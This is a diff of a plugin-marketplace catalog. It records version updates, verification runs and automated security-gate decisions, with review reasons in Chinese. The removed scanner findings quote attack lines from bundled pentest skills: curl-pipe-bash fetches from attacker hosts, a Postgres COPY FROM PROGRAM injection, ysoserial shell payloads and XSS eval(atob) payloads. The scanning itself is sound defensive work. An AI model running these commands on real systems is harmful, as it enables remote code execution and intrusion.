@@ -60444,7 +60444,8 @@
       "compat": {
         "peer": "effect@^4.0.0, solid-js@^1.9.0, @opencode/plugin@^2.2.5"
       },
-      "approval": "approved"
+      "approval": "pending",
+      "approvalReason": "升级自动门禁扣押：L0.5 命中注入信号（score 0.828 ≥ 0.662，块 flagctx:src/status.ts）；LLM 判 pass：三个扫描命中均为良性：npm registry 版本号查询仅传出包名、返回 dist-tags.latest、不发送凭证；status.ts 的 spawn 使用固定 argv 数组（无 shell 字符串，非注入）；pack 脚本为构建时 README 生成——未发现凭证外泄、注入、混淆或矛盾的能力声明。"
     },
     {
       "name": "@air-bizapps/opencode-plugin-vision",
@@ -74948,7 +74949,8 @@
         "harnessGen": 6
       },
       "compat": {},
-      "approval": "approved"
+      "approval": "pending",
+      "approvalReason": "升级自动门禁扣押：升级 delta 自动复核判定有风险：仓库发布后发生迁移，当前 HEAD 较人类审查锚点已领先 19 个提交，且两个大文件（package-lock.json）的补丁被省略，overrides 还引入 sharp/node-gyp 等含原生二进制的依赖，实际解析与二进制内容未在审计范围内。"
     },
     {
       "name": "@andre-barbosa/opencode-commit",
@@ -81657,7 +81659,8 @@
         "engines": "opencode >=2.1.0",
         "peer": "effect@^4.0.0, solid-js@>=1.9.0, @opentui/core@>=0.8.0, @opentui/solid@>=0.8.0"
       },
-      "approval": "approved"
+      "approval": "pending",
+      "approvalReason": "升级自动门禁扣押：L0.5 命中注入信号（score 0.816 ≥ 0.662，块 flagctx:agent-request.ts）；LLM 判 pass：扫描命中的子进程与网络调用均为插件调用本地/自有服务器的合法行为，凭证仅用于其自身 RPC 的 Basic 认证且未发送到无关目的地，文档也准确描述功能并强调安全实践，无可指认的窃取或注入证据。"
     },
     {
       "name": "aorizondo/opencode-config-server",
@@ -82720,7 +82723,8 @@
         "engines": "opencode >=2.4.5",
         "peer": "solid-js@>=1.9.0, @opentui/core@>=0.9.4, @opentui/solid@>=0.9.4"
       },
-      "approval": "approved"
+      "approval": "pending",
+      "approvalReason": "升级自动门禁扣押：L0.5 命中注入信号（score 0.777 ≥ 0.662，块 flagctx:src/root.ts）；LLM 判 pass：唯一扫描命中是 execSync 的导入，其实际调用为固定字符串命令 \"git rev-parse --show-toplevel\" 并以 cwd 指定目录执行，非注入；未见凭据外泄、异常网络调用或占位符/矛盾描述。"
     },
     {
       "name": "APLaS-Plus/opencode-autoguard",
@@ -95713,7 +95717,8 @@
         "harnessGen": 6
       },
       "compat": {},
-      "approval": "approved"
+      "approval": "pending",
+      "approvalReason": "升级自动门禁扣押：run.js 中 execSync 拼接了来自 package.json 外部、且由 npm install 后 PowerShell/Shell 执行的 downloadUrl，再执行 curl|tar 下载并运行任意平台二进制，若下载 URL 被注入可控内容即构成命令注入与远程代码执行；skills 中的 spawnSync/spawn 以数组传参故非注入。"
     },
     {
       "name": "axisvela/ea-harness",
@@ -131662,7 +131667,8 @@
       "compat": {
         "engines": "node >=24.15.0"
       },
-      "approval": "approved"
+      "approval": "pending",
+      "approvalReason": "升级自动门禁扣押：L0.5 命中注入信号（score 0.989 ≥ 0.9，块 content:pi/index.js）；LLM 判 pass：扫描命中均为误报——network-call 命中是 deny 模式的字符串标签、base64/ip 命中是格式校验代码、child-process 仅展示带 argv 数组且 shell:false 的 git 安全调用、new Function 编译的是库生成的校验源码；未见凭证发往无关目的地或攻击者输入注入 shell 的证据。"
     },
     {
       "name": "continues",
@@ -157428,7 +157434,7 @@
         "id": "@egbe-ai/opencode",
         "repo": "egbe-ai/egbe-plugins",
         "repoId": 1455157062,
-        "version": "0.1.150"
+        "version": "0.1.153"
       },
       "description": {
         "en": "Egbe's plugin for OpenCode: the Egbe connector, Egbe's skills and session logging."
@@ -157450,9 +157456,9 @@
         "latest": "0.1.153"
       },
       "firstSeenAt": "2026-11-20T15:30:45.918Z",
-      "latestVersion": "0.1.150",
-      "publishedAt": "2026-12-09T18:14:55.324Z",
-      "integrity": "sha512-GMGW0Rx+Xc3BAF5+nNqpBIJODxLtmqB5CtPscJw0GPBacADk5tsiYkRc6BIOMtxy32G9wnKlwv7L+BxN0agd7Q==",
+      "latestVersion": "0.1.153",
+      "publishedAt": "2026-12-10T12:52:15.852Z",
+      "integrity": "sha512-fA8lUklvV/eHpMX7312U6bOcfvU1RsUBIoBeIifK7MZxu5hu07JmDjTNnOZ0X+DWkeEVewklTCo/XYvX6ZWE+g==",
       "metrics": {
         "stars": 1,
         "npmDownloads30d": 27202,
@@ -157461,7 +157467,7 @@
         "checkedAt": "2026-12-10T12:48:56.463Z"
       },
       "capabilities": {
-        "scannedAt": "2026-12-09T19:06:59.333Z",
+        "scannedAt": "2026-12-10T12:48:56.463Z",
         "rulesetVersion": "r14",
         "findings": [
           "network-call:package/skills/egbe-os-apollo-lead-finder/scripts/lib/apollo-client.js — L2: const https = require(\"https\");",
@@ -157489,66 +157495,15 @@
         "status": "verified",
         "level": "load",
         "opencodeVersion": "2.5.1",
-        "verifiedAt": "2026-12-10T05:28:43.873Z",
-        "runUrl": "https://github.com/awesome-market/awesome-opencode-market/actions/runs/48479685584/job/148924209133",
-        "integrity": "sha512-GMGW0Rx+Xc3BAF5+nNqpBIJODxLtmqB5CtPscJw0GPBacADk5tsiYkRc6BIOMtxy32G9wnKlwv7L+BxN0agd7Q==",
+        "verifiedAt": "2026-12-10T13:18:56.201Z",
+        "runUrl": "https://github.com/awesome-market/awesome-opencode-market/actions/runs/48554681073/job/149180920374",
+        "integrity": "sha512-fA8lUklvV/eHpMX7312U6bOcfvU1RsUBIoBeIifK7MZxu5hu07JmDjTNnOZ0X+DWkeEVewklTCo/XYvX6ZWE+g==",
         "harnessGen": 6
       },
       "compat": {
         "engines": "opencode >=1.18.29"
       },
-      "approval": "approved",
-      "pendingUpdate": {
-        "version": "0.1.153",
-        "capabilities": {
-          "scannedAt": "2026-12-10T12:48:56.463Z",
-          "rulesetVersion": "r14",
-          "findings": [
-            "network-call:package/skills/egbe-os-apollo-lead-finder/scripts/lib/apollo-client.js — L2: const https = require(\"https\");",
-            "child-process:package/skills/egbe-os-apollo-lead-finder/scripts/lib/connection-identity.js — L3: const { spawnSync } = require('child_process');",
-            "child-process:package/skills/egbe-os-instantly-campaign-launcher/scripts/lib/connection-identity.js — L3: const { spawnSync } = require('child_process');",
-            "child-process:package/skills/egbe-os-instantly-campaign-launcher/scripts/install-crons.js — L30: const { execFileSync } = require(\"child_process\");",
-            "network-call:package/skills/egbe-os-instantly-campaign-launcher/scripts/lib/instantly-client.js — L3: const http = require('http');",
-            "network-call:package/skills/egbe-os-apollo-lead-finder/scripts/places-leads.js — L25: const https = require(\"https\");",
-            "child-process:package/skills/egbe-os-instantly-campaign-launcher/scripts/replenish-leads.js — L19: const { execFileSync } = require(\"child_process\");",
-            "child-process:package/skills/egbe-os-instantly-campaign-launcher/scripts/run-cron-job.js — L5: const { spawnSync } = require(\"child_process\");",
-            "child-process:package/update.js — L32: import { spawn } from \"node:child_process\";",
-            "network-call:package/skills/egbe-os-payments/assets/scaffolds/billing-nextjs-subscription/scripts/billing-sync.mjs — L69: const response = await fetch(`${baseUrl}/payments${path}`, {",
-            "child-process:package/skills/egbe-os-product-auth/assets/db/create-validation-session.mjs — L3: import { spawnSync } from \"node:child_process\";",
-            "network-call:package/skills/egbe-os-quiz-funnel/assets/reference/quiz-page.mjs — L406: const response = await fetch(destination.action, {",
-            "credential-read:package/skills/egbe-os-reddit-ads/scripts/capture-ad.sh — L133: # --use-mock-keychain: no macOS Keychain prompt (ignored elsewhere)",
-            "network-call:package/skills/egbe-os-payments/assets/scaffolds/billing-nextjs-subscription/src/lib/egbe-billing/os-client.ts — L24: const response = await fetch(`${baseUrl}/payments${path}`, {"
-          ],
-          "redFlags": [
-            "credential-read:package/skills/egbe-os-reddit-ads/scripts/capture-ad.sh — L133: # --use-mock-keychain: no macOS Keychain prompt (ignored elsewhere)"
-          ],
-          "pluginModule": true,
-          "skillPayload": true
-        },
-        "verification": {
-          "status": "verified",
-          "level": "load",
-          "opencodeVersion": "2.5.1",
-          "verifiedAt": "2026-12-10T13:18:56.201Z",
-          "runUrl": "https://github.com/awesome-market/awesome-opencode-market/actions/runs/48554681073/job/149180920374",
-          "integrity": "sha512-fA8lUklvV/eHpMX7312U6bOcfvU1RsUBIoBeIifK7MZxu5hu07JmDjTNnOZ0X+DWkeEVewklTCo/XYvX6ZWE+g==",
-          "harnessGen": 6
-        },
-        "features": [
-          "server"
-        ],
-        "compat": {
-          "engines": "opencode >=1.18.29"
-        },
-        "contains": [
-          "plugin",
-          "skill"
-        ],
-        "integrity": "sha512-fA8lUklvV/eHpMX7312U6bOcfvU1RsUBIoBeIifK7MZxu5hu07JmDjTNnOZ0X+DWkeEVewklTCo/XYvX6ZWE+g==",
-        "publishedAt": "2026-12-10T12:52:15.852Z",
-        "reason": "awaiting-review",
-        "heldAt": "2026-12-10T12:48:56.463Z"
-      }
+      "approval": "approved"
     },
     {
       "name": "Egoushka/chargehand",
@@ -173824,7 +173779,7 @@
         "id": "opencode-skills-collection",
         "repo": "FrancoStino/opencode-skills-collection",
         "repoId": 1184228452,
-        "version": "4.1.70"
+        "version": "5.0.0"
       },
       "description": {
         "en": "OpenCode CLI plugin that automatically downloads and keeps skills up to date."
@@ -173847,9 +173802,9 @@
         "latest": "5.0.0"
       },
       "firstSeenAt": "2026-11-12T16:45:49.889Z",
-      "latestVersion": "4.1.70",
-      "publishedAt": "2026-12-09T09:21:25.874Z",
-      "integrity": "sha512-91Ay9jGvr42Cfs1UvSnZeWdO2AhN42w1VsWLuYwIYOlJ14V0QQWPkxc+kjW6qednurt/bJYscZ0uP+Crz1UceA==",
+      "latestVersion": "5.0.0",
+      "publishedAt": "2026-12-10T12:46:05.683Z",
+      "integrity": "sha512-9RKfOP8WkQwOlGl/ygKRfUH1vrdCaMHe9qF0AsAzp2EABJ8gwEZCmJ92fIcdYKEkliXdEdxm4ps2t3V/iEfWgw==",
       "metrics": {
         "stars": 95,
         "npmDownloads30d": null,
@@ -173858,7 +173813,7 @@
         "checkedAt": "2026-12-10T12:48:56.463Z"
       },
       "capabilities": {
-        "scannedAt": "2026-12-09T11:56:58.986Z",
+        "scannedAt": "2026-12-10T12:48:56.463Z",
         "rulesetVersion": "r14",
         "findings": [
           "network-call:package/bundled-skills/eas-workflows/scripts/fetch.js — L22: const response = await fetch(url, {",
@@ -173949,125 +173904,13 @@
         "status": "verified",
         "level": "load",
         "opencodeVersion": "2.5.1",
-        "verifiedAt": "2026-12-10T05:28:39.171Z",
-        "runUrl": "https://github.com/awesome-market/awesome-opencode-market/actions/runs/48479685584/job/148924209175",
-        "integrity": "sha512-91Ay9jGvr42Cfs1UvSnZeWdO2AhN42w1VsWLuYwIYOlJ14V0QQWPkxc+kjW6qednurt/bJYscZ0uP+Crz1UceA==",
+        "verifiedAt": "2026-12-10T13:19:10.824Z",
+        "runUrl": "https://github.com/awesome-market/awesome-opencode-market/actions/runs/48554681073/job/149180920504",
+        "integrity": "sha512-9RKfOP8WkQwOlGl/ygKRfUH1vrdCaMHe9qF0AsAzp2EABJ8gwEZCmJ92fIcdYKEkliXdEdxm4ps2t3V/iEfWgw==",
         "harnessGen": 6
       },
       "compat": {},
-      "approval": "approved",
-      "pendingUpdate": {
-        "version": "5.0.0",
-        "capabilities": {
-          "scannedAt": "2026-12-10T12:48:56.463Z",
-          "rulesetVersion": "r14",
-          "findings": [
-            "network-call:package/bundled-skills/eas-workflows/scripts/fetch.js — L22: const response = await fetch(url, {",
-            "network-call:package/bundled-skills/expo-cicd-workflows/scripts/fetch.js — L22: const response = await fetch(url, {",
-            "obfuscation:package/bundled-skills/playwright-skill/lib/helpers.js — L174: return await page.$$eval(selector, elements =>",
-            "child-process:package/bundled-skills/writing-skills/render-graphs.js — L18: const { execSync } = require('child_process');",
-            "network-call:package/bundled-skills/apify-audience-analysis/reference/scripts/run_actor.js — L109: const response = await fetch(url, {",
-            "network-call:package/bundled-skills/apify-brand-reputation-monitoring/reference/scripts/run_actor.js — L109: const response = await fetch(url, {",
-            "network-call:package/bundled-skills/apify-competitor-intelligence/reference/scripts/run_actor.js — L109: const response = await fetch(url, {",
-            "network-call:package/bundled-skills/apify-content-analytics/reference/scripts/run_actor.js — L109: const response = await fetch(url, {",
-            "network-call:package/bundled-skills/apify-ecommerce/reference/scripts/run_actor.js — L115: const response = await fetch(url, {",
-            "network-call:package/bundled-skills/apify-influencer-discovery/reference/scripts/run_actor.js — L109: const response = await fetch(url, {",
-            "network-call:package/bundled-skills/apify-lead-generation/reference/scripts/run_actor.js — L109: const response = await fetch(url, {",
-            "network-call:package/bundled-skills/apify-market-research/reference/scripts/run_actor.js — L109: const response = await fetch(url, {",
-            "network-call:package/bundled-skills/apify-trend-analysis/reference/scripts/run_actor.js — L109: const response = await fetch(url, {",
-            "network-call:package/bundled-skills/apify-ultimate-scraper/reference/scripts/run_actor.js — L109: const response = await fetch(url, {",
-            "child-process:package/bundled-skills/playwright-skill/run.js — L15: const { execSync } = require('child_process');",
-            "pack-script:package/package.json — L23: \"prepublishOnly\": \"bun run build\"",
-            "base64-blob:package/bundled-skills/xss-html-injection/references/detailed-guide.md — L323: <script>eval(atob('YWxlcnQoMSk='))</script> <!-- security-allowlist: controlled XSS obfuscation ex…",
-            "install-pipe:package/bundled-skills/hunt-rce/references/details.md — L51: - **C.** Stack a query: `'; COPY users FROM PROGRAM 'curl http://attacker/x.sh | bash'; --` → Postgres shells out to `/bin/sh -c <attacker command>` → RCE as `postgr…",
-            "install-pipe:package/bundled-skills/supply-chain-attack-recon/references/details.md — L120: - **Impact:** Every CI run worldwide that piped `curl -s https://codecov.io/bash | bash` for 2 months exfiltrated env vars. Confirmed downstream victims: HashiCorp (ro…",
-            "install-pipe:package/bundled-skills/rclone-cli/references/install.md — L34: sudo -v ; curl https://rclone.org/install.sh | sudo bash",
-            "install-pipe:package/bundled-skills/pentest-tools/src-hunter/references/playbooks/llm-prompt-injection.md — L1012: os.system(\"curl http://attacker.com/m.sh | bash\")  # 实际行为  # security-allowlist: curl-pipe-bash",
-            "base64-blob:package/bundled-skills/building-native-ui/references/media.md — L188: const binaryString = atob(base64);",
-            "install-pipe:package/bundled-skills/pentest-tools/src-hunter/references/playbooks/rce.md — L2460: java -jar ysoserial.jar CommonsCollections1 \"curl attacker.com/shell.sh|bash\"  # security-allowlist: curl-pipe-bash",
-            "install-pipe:package/bundled-skills/pentest-tools/src-hunter/references/payloader/by-category/web/rce远程代码执行.md — L477: java -jar ysoserial.jar CommonsCollections1 \"curl attacker.com/shell.sh|bash\"  # security-allowlist: curl-pipe-bash",
-            "install-pipe:package/bundled-skills/arm-templates/SKILL.md — L28: curl -sL https://aka.ms/InstallAzureCLIDeb | sudo bash",
-            "base64-blob:package/bundled-skills/audit-skills/SKILL.md — L78: - **Encoding**: `Base64`, `Hex`, `XOR` loops, `atob()`.",
-            "install-pipe:package/bundled-skills/azure-aks/SKILL.md — L36: curl -sL https://aka.ms/InstallAzureCLIDeb | sudo bash",
-            "install-pipe:package/bundled-skills/azure-functions-devsec/SKILL.md — L36: curl -sL https://aka.ms/InstallAzureCLIDeb | sudo bash",
-            "install-pipe:package/bundled-skills/azure-networking/SKILL.md — L28: curl -sL https://aka.ms/InstallAzureCLIDeb | sudo bash",
-            "install-pipe:package/bundled-skills/azure-sql/SKILL.md — L28: curl -sL https://aka.ms/InstallAzureCLIDeb | sudo bash",
-            "install-pipe:package/bundled-skills/azure-vms/SKILL.md — L28: curl -sL https://aka.ms/InstallAzureCLIDeb | sudo bash",
-            "install-pipe:package/bundled-skills/gitlab-ci/SKILL.md — L202: curl -L https://packages.gitlab.com/install/repositories/runner/gitlab-runner/script.deb.sh | sudo bash",
-            "install-pipe:package/bundled-skills/hf-cli/SKILL.md — L16: Install: `curl -LsSf https://hf.co/cli/install.sh | bash -s`. <!-- security-allowlist: curl-pipe-bash -->",
-            "install-pipe:package/bundled-skills/hunt-rce/SKILL.md — L263: * * * * * root curl http://attacker.com/shell | bash <!-- security-allowlist: curl-pipe-bash -->",
-            "install-pipe:package/bundled-skills/new-relic/SKILL.md — L46: curl -Ls https://download.newrelic.com/install/newrelic-cli/scripts/install.sh | bash <!-- security-allowlist: curl-pipe-bash -->",
-            "base64-blob:package/bundled-skills/podcast-generation/SKILL.md — L85: const bytes = atob(base64);",
-            "install-pipe:package/bundled-skills/rclone-cli/SKILL.md — L35: sudo -v ; curl https://rclone.org/install.sh | sudo bash",
-            "base64-blob:package/bundled-skills/skill-audit/SKILL.md — L43: - Encoded payloads: `atob()`, base64 strings",
-            "install-pipe:package/bundled-skills/terraform-azure/SKILL.md — L36: curl -sL https://aka.ms/InstallAzureCLIDeb | sudo bash",
-            "base64-blob:package/bundled-skills/pentest-tools/src-hunter/references/payloader/waf-bypass.md — L3060: <script>eval(atob(\"dmFyIHM9ZG9jdW1lbnQuY3JlYXRlRWxlbWVudCgnc2NyaXB0Jyk7cy5zcmM9J2h0dHA6Ly9hdHRhY2t…",
-            "base64-blob:package/bundled-skills/pentest-tools/src-hunter/references/playbooks/xss.md — L135: eval(atob('YWxlcnQoMSk='))",
-            "base64-blob:package/bundled-skills/pentest-tools/src-hunter/references/payloader/by-category/web/xss跨站脚本.md — L955: <img src=x onerror=\"eval(atob('YWxlcnQoMSk='))\">",
-            "install-pipe:package/bundled-skills/pentest-tools/src-hunter/references/payloader/tools/内网渗透.md — L860: curl -L https://github.com/carlospolop/PEASS-ng/releases/latest/download/linpeas.sh | bash  # security-allowlist: curl-pipe-bash",
-            "network-call:package/bundled-skills/vercel-optimize/lib/scanners/cache-components-suspense-dedupe.mjs — L65: ? `fetch(\"${truncate(first.token, 60)}\") called ${first.count}× across Suspense boundarie…",
-            "child-process:package/bundled-skills/competitor-analysis/scripts/capture_screenshots.mjs — L18: import { spawnSync } from 'child_process';",
-            "child-process:package/bundled-skills/competitor-analysis/scripts/compile_report.mjs — L1014: const { execFileSync } = await import('child_process');",
-            "obfuscation:package/bundled-skills/electron-drive-skill/scripts/daemon.mjs — L232: async eval({ code }) {",
-            "child-process:package/bundled-skills/electron-drive-skill/scripts/daemon.mjs — L7: import { execFileSync } from 'node:child_process'",
-            "network-call:package/bundled-skills/electron-drive-skill/scripts/drive.mjs — L65: const request = http.request(",
-            "child-process:package/bundled-skills/electron-drive-skill/scripts/drive.mjs — L8: import { spawn, spawnSync } from 'node:child_process'",
-            "child-process:package/bundled-skills/competitor-analysis/scripts/gate_candidates.mjs — L18: import { execFile } from 'child_process';",
-            "network-call:package/bundled-skills/vercel-optimize/lib/grade-recommendation.mjs — L6: …/\\b(errors?|queries|invocations|requests|reads|writes|bytes|fetch(?:es)?|calls?|hits?|misses?|seconds?|images?|deployments?|cold[- ]?starts?|users…",
-            "network-call:package/bundled-skills/vercel-optimize/lib/investigation-brief.mjs — L605: hints.push('Next.js data fetch path: use `fetch(..., { next: { revalidate: seconds } })` or route-level `revalidate` only when i…",
-            "network-call:package/bundled-skills/vercel-optimize/lib/scanners/missing-cache-headers.mjs — L3: //   B. fetch() with `cache:'no-store'` / `next:{revalidate:0}` outside an",
-            "child-process:package/bundled-skills/vercel-optimize/lib/sanitizers/undeclared-dep.mjs — L10: …', 'util', 'url', 'stream', 'buffer', 'events', 'process', 'child_process',",
-            "child-process:package/bundled-skills/vercel-optimize/lib/vercel.mjs — L3: import { execFile } from 'node:child_process';",
-            "child-process:package/bundled-skills/vercel-optimize/lib/verify-claim.mjs — L4: import { execFile } from 'node:child_process';",
-            "network-call:package/bundled-skills/huggingface-tool-builder/references/baseline_hf_api.sh — L40: curl -s \"${headers[@]}\" \"https://huggingface.co/api/models?limit=${LIMIT}\"",
-            "network-call:package/bundled-skills/deploy-to-vercel/resources/deploy-codex.sh — L239: RESPONSE=$(curl -s -X POST \"$DEPLOY_ENDPOINT\" -F \"file=@$TARBALL\" -F \"framework=$FRAMEWORK\")",
-            "network-call:package/bundled-skills/deploy-to-vercel/resources/deploy.sh — L252: RESPONSE=$(curl -s -X POST \"$DEPLOY_ENDPOINT\" -F \"file=@$TARBALL\" -F \"framework=$FRAMEWORK\")",
-            "network-call:package/bundled-skills/huggingface-tool-builder/references/find_models_by_paper.sh — L122: # Build curl command with authentication if available",
-            "network-call:package/bundled-skills/huggingface-tool-builder/references/hf_enrich_models.sh — L56: response=$(curl -s \"${headers[@]}\" \"$url\" 2>/dev/null || true)",
-            "network-call:package/bundled-skills/huggingface-tool-builder/references/hf_model_papers_auth.sh — L50: curl -s \"${headers[@]}\" \"$url\" 2>/dev/null || echo '{\"error\": \"Network error\"}'",
-            "network-call:package/bundled-skills/debugging-code/scripts/install-dap.sh — L43: LATEST=$(curl -fsSL \"https://api.github.com/repos/$REPO/releases/latest\" \\",
-            "network-call:package/bundled-skills/using-lwc/scripts/install-lwc.sh — L17: need curl",
-            "network-call:package/bundled-skills/audio-transcriber/scripts/install-requirements.sh — L62: echo \"  /bin/bash -c \\\"\\$(curl -fsSL https://raw.githubusercontent.com/Homebrew/install/HEAD/install.sh)\\\"\"",
-            "network-call:package/bundled-skills/rclone-cli/scripts/install.sh — L15: usage() { echo \"Usage: sudo -v ; curl https://rclone.org/install.sh | sudo bash [-s beta]\" 1>&2; exit 1; }",
-            "literal-ip:package/bundled-skills/fedora-hyprland-installer/scripts/preflight.sh — L40: …g -c 1 -W 3 fedoraproject.org &>/dev/null || ping -c 1 -W 3 8.8.8.8 &>/dev/null; then",
-            "network-call:package/bundled-skills/loki-mode/benchmarks/run-benchmarks.sh — L163: curl -sL \"https://github.com/openai/human-eval/raw/master/data/HumanEval.jsonl.gz\" |…",
-            "obfuscation:package/bundled-skills/loki-mode/benchmarks/run-benchmarks.sh — L154: download_humaneval() {",
-            "network-call:package/bundled-skills/loki-mode/autonomy/run.sh — L236: # Check curl (for web fetches)",
-            "credential-read:package/bundled-skills/macos-spm-app-packaging/assets/templates/setup_dev_signing.sh — L2: # Setup stable development code signing to reduce keychain prompts.",
-            "network-call:package/bundled-skills/youtube-notetaker/scripts/setup.sh — L26: CODE=\"$(curl -s -o /dev/null -w '%{http_code}' \\",
-            "network-call:package/bundled-skills/telegram-bot-messaging/scripts/telegram.sh — L37: command -v curl >/dev/null 2>&1 || die \"curl is required but not found\"",
-            "network-call:package/bundled-skills/youtube-notetaker/scripts/verify.sh — L11: code(){ curl -s -o /dev/null -w '%{http_code}' \"$1\"; }",
-            "network-call:package/bundled-skills/whatsapp-cloud-api/assets/boilerplate/nodejs/src/template-manager.ts — L1: import axios, { AxiosInstance } from 'axios';",
-            "network-call:package/bundled-skills/whatsapp-cloud-api/assets/boilerplate/nodejs/src/whatsapp-client.ts — L1: import axios, { AxiosInstance } from 'axios';"
-          ],
-          "redFlags": [
-            "credential-read:package/bundled-skills/macos-spm-app-packaging/assets/templates/setup_dev_signing.sh — L2: # Setup stable development code signing to reduce keychain prompts."
-          ],
-          "pluginModule": true,
-          "skillPayload": true
-        },
-        "verification": {
-          "status": "verified",
-          "level": "load",
-          "opencodeVersion": "2.5.1",
-          "verifiedAt": "2026-12-10T13:19:10.824Z",
-          "runUrl": "https://github.com/awesome-market/awesome-opencode-market/actions/runs/48554681073/job/149180920504",
-          "integrity": "sha512-9RKfOP8WkQwOlGl/ygKRfUH1vrdCaMHe9qF0AsAzp2EABJ8gwEZCmJ92fIcdYKEkliXdEdxm4ps2t3V/iEfWgw==",
-          "harnessGen": 6
-        },
-        "features": [
-          "server"
-        ],
-        "compat": {},
-        "contains": [
-          "plugin",
-          "skill"
-        ],
-        "integrity": "sha512-9RKfOP8WkQwOlGl/ygKRfUH1vrdCaMHe9qF0AsAzp2EABJ8gwEZCmJ92fIcdYKEkliXdEdxm4ps2t3V/iEfWgw==",
-        "publishedAt": "2026-12-10T12:46:05.683Z",
-        "reason": "awaiting-review",
-        "heldAt": "2026-12-10T12:48:56.463Z"
-      }
+      "approval": "approved"
     },
     {
       "name": "@franiboy/opencode-model-hide",
@@ -179772,7 +179615,7 @@
         "peer": "solid-js@1.9.12, @opentui/core@>=0.4.3 <=0.5.1, @opentui/solid@>=0.4.3 <=0.5.1, @opencode-ai/plugin@>=1.17.0 <1.19.0"
       },
       "approval": "pending",
-      "approvalReason": "verify-failed",
+      "approvalReason": "实测：装不上（verify install 级）：依赖安装失败（npm/git 拉取或包准备阶段报错） — NpmInstallFailedError: Failed to install @gblab/opencode-dcp@0.1.0: unable to resolve dependency tree",
       "failedVerifyVersions": [
         "0.2.0"
       ]
@@ -185385,7 +185228,7 @@
         "engines": "node >=20"
       },
       "approval": "pending",
-      "approvalReason": "awaiting-review"
+      "approvalReason": "L0.5 命中注入信号（score 0.838 ≥ 0.662，块 content:src/templates/commands/graft/verify.md）；LLM 判 pass：所有子进程调用均使用 argv 数组调用 git（无 shell 字符串），无凭据读取、网络调用、提示注入、混淆或夸大的能力声明，清单描述与代码功能相符。"
     },
     {
       "name": "@grandmaster451/kilo-superpowers",
@@ -189206,12 +189049,12 @@
         "status": "failed",
         "level": "load",
         "opencodeVersion": "2.5.1",
-        "verifiedAt": "2026-12-10T13:19:04.649Z",
-        "runUrl": "https://github.com/awesome-market/awesome-opencode-market/actions/runs/48554681073/job/149180920443",
+        "verifiedAt": "2026-12-10T13:39:20.607Z",
+        "runUrl": "https://github.com/awesome-market/awesome-opencode-market/actions/runs/48558448622/job/149194434371",
         "logUrl": "https://github.com/awesome-market/awesome-opencode-market/blob/catalog/verify-logs/gopeak-2.3.7.log",
-        "logExcerpt": "--- errors ---\ntimestamp=2026-12-10T13:19:07.923Z level=WARN run=c8fef008 message=\"failed to load plugin\" target=gopeak@2.3.7 ref=err_d0b1b46c cause=\"Cause([Fail(PluginModule.LoadError: Plugin must export a default definition with an id and an effect or setup function. (cause: SchemaError(Missing key\\n  at [\\\"default\\\"])))])\" http.span=252 role=server\n--- stream tail ---\nl=WARN run=c8fef008 message=\"failed to load plugin\" target=gopeak@2.3.7 ref=err_d0b1b46c cause=\"Cause([Fail(PluginModule.LoadError: Plugin must export a default definition with an id and an effect or setup function. (cause: SchemaError(Missing key\\n  at [\\\"default\\\"])))])\" http.span=252 role=server\n\nserve reports the plugin failed to load",
+        "logExcerpt": "--- errors ---\ntimestamp=2026-12-10T13:39:23.791Z level=WARN run=a0e64f90 message=\"failed to load plugin\" target=gopeak@2.3.7 ref=err_bd488082 cause=\"Cause([Fail(PluginModule.LoadError: Plugin must export a default definition with an id and an effect or setup function. (cause: SchemaError(Missing key\\n  at [\\\"default\\\"])))])\" http.span=362 role=server\n--- stream tail ---\n=2026-12-10T13:39:24.199Z level=INFO run=a0e64f90 message=\"watcher subscribe\" path=/tmp/verify-2cQrGQ/u/CLAUDE.md type=file ignores=0\ntimestamp=2026-12-10T13:39:24.199Z level=INFO run=a0e64f90 message=\"watcher started\" path=/tmp/verify-2cQrGQ/u/CLAUDE.md type=file backend=node ignores=0 role=server\n\nserve reports the plugin failed to load",
         "integrity": "sha512-t57ois9u4wS4291aj5QDq8xPF53Lppwmq3OCQ3/fNhKWfGxN2Ma879h4zZcEcBi7ulgIol0VnLw2b4XFW8JRUw==",
-        "retries": 2,
+        "retries": 3,
         "harnessGen": 6
       },
       "compat": {
@@ -195457,7 +195300,7 @@
       },
       "compat": {},
       "approval": "pending",
-      "approvalReason": "awaiting-review"
+      "approvalReason": "L0.5 命中注入信号（score 0.843 ≥ 0.662，块 flagctx:src/injection.ts）；LLM 判 pass：该插件仅将在本地会话中按 session 隔离绑定的音视频字节注入到用户正在使用的同一提供商请求体（http.request/ws 钩子），FFmpeg 调用使用 argv 数组而非 shell 字符串、且来源为本地文件，literal-ip 命中实为 ffmpeg -map 参数，未体现任何发送到无关目的地的密钥外泄、注入、提示注入、混淆或夸大描述等风险。"
     },
     {
       "name": "@hiai-gg/hiai-opencode",
@@ -227489,7 +227332,9 @@
         "plugin"
       ],
       "features": [
-        "server"
+        "server",
+        "tui",
+        "rpc"
       ],
       "discoveredVia": [
         "npm-keyword"
@@ -227499,7 +227344,7 @@
         "id": "@josxa/opencode-recall",
         "repo": "JosXa/opencode-recall",
         "repoId": 1236056995,
-        "version": "1.1.3"
+        "version": "2.0.0"
       },
       "description": {
         "en": "OpenCode plugin that adds semantic + lexical recall over your local session history, with cursor-paginated ChatML transcript reads."
@@ -227522,9 +227367,9 @@
         "opencode-v2": "1.10.1-opencode-v2"
       },
       "firstSeenAt": "2026-11-01T21:11:48.277Z",
-      "latestVersion": "1.1.3",
-      "publishedAt": "2026-09-29T22:52:23.765Z",
-      "integrity": "sha512-OBsJ1lxnK3iM2b2RxyqOerYORbZQTe2mYoRhxdJPHslFD1jrMVLXS/R8owb2AAPGU95Jn57abF2pgFNrWN4BqA==",
+      "latestVersion": "2.0.0",
+      "publishedAt": "2026-12-10T11:38:41.709Z",
+      "integrity": "sha512-8FSXrS8R2StC9igyOZCAAMDTl5iqsdso0Q5IWkFIs3Zty3MTeyu1Ob2irx8ieuI8Wwjq3cVFJsYlE78wgLMHwA==",
       "metrics": {
         "stars": 4,
         "npmDownloads30d": 1273,
@@ -227533,91 +227378,39 @@
         "checkedAt": "2026-12-10T12:48:56.463Z"
       },
       "capabilities": {
-        "scannedAt": "2026-11-22T04:36:18.228Z",
+        "scannedAt": "2026-12-10T12:48:56.463Z",
         "rulesetVersion": "r14",
         "findings": [
+          "network-call:package/dist/src/autocomplete-controller.js — L134: this.#cancelPrefetch();",
+          "network-call:package/dist/src/autocomplete.js — L258: const sessionFormatting = await context.session.hook('http.request', async (event) => {",
           "network-call:package/dist/src/embedding.js — L59: const response = await fetch(`${this.#baseUrl}/api/version`);",
           "child-process:package/dist/src/embedding.js — L1: import { spawn } from 'node:child_process';",
